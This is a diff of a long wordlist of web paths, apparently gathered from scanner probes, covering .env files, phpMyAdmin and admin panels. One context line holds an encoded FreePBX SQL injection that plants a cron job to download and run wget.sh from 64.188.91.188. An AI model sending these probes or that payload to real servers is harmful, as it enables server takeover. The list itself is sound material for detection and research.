@@ -2075,6 +2075,7 @@ _phpmyadmin_/index.php?lang=en
 _rsc
 account/.env
 admin.jhtml
+admin/assets/images/support.png
 admin/db/index.php?lang=en
 admin/index.php?lang=en
 admin/phpMyAdmin/index.php?lang=en
@@ -4061,7 +4062,6 @@ admin/@vite/client
 admin/admin_phpinfo%2ephp4
 admin/adminer%2ephp
 admin/ajax.php?module=FreePBX%5Cmodules%5Cendpoint%5Cajax&command=model&template=x&model=model&brand=x%27+%3BINSERT+INTO+cron_jobs+%28modulename%2Cjobname%2Ccommand%2Cclass%2Cschedule%2Cmax_runtime%2Cenabled%2Cexecution_order%29+VALUES+%28%27sysadmin%27%2C%27bkcbwh%27%2C%27cd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+freepbx%27%2CNULL%2C%27%2A+%2A+%2A+%2A+%2A%27%2C30%2C1%2C1%29+--+
-admin/assets/images/support.png
 admin/auth.json
 admin/backend/.env
 admin/config
@@ -13548,6 +13548,7 @@ zzj7o3d11ltwob
 zzq182.aspx
 zzq246.aspx
 zzq88.aspx
+zzz
 zzz/.env
 ~/api/loginSrp1
 ~login
